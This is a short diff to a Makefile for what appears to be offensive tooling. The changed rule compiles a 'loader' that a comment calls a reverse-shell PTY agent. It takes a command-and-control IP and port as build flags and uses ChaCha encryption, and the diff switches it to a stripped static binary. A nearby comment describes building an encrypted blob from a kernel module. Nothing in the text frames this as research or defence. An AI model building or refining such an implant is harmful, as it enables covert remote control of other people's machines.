@@ -209,7 +209,7 @@ $(RELEASE_DIR)/chacha_tool: $(CHACHA_TOOL_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
 
 # ---- Loader: revshell PTY agent ----
 $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
-	gcc -std=c99 -Os -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) -lutil
+	gcc -std=c99 -Os -static -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) -lutil
 	strip $@
 
 # ---- Encrypted blob from .ko (key-separated: nonce+ct only) ----
